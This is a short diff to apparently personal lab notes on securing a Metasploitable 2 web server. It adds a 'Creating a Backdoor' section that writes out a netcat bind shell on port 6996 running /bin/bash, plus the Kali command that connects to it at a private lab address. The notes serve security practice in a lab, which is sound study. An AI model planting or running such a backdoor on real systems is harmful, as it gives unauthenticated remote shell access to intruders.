@@ -108,7 +108,11 @@
 * There are many more ways to secure the metasploitable 2 web server, but most of it comes down to getting rid of unneeded programs and updating the ones needed.
 
 # Creating a Backdoor
-* knockd and netcat
+## On Metasploitable
+* `nc –l -p 6996 -e /bin/bash`
+
+## On Kali
+* `nc 192.168.1.83 6996`
 
 # Setting up Nessus
 * Register at this [link.](https://www.tenable.com/products/nessus/nessus-essentials)
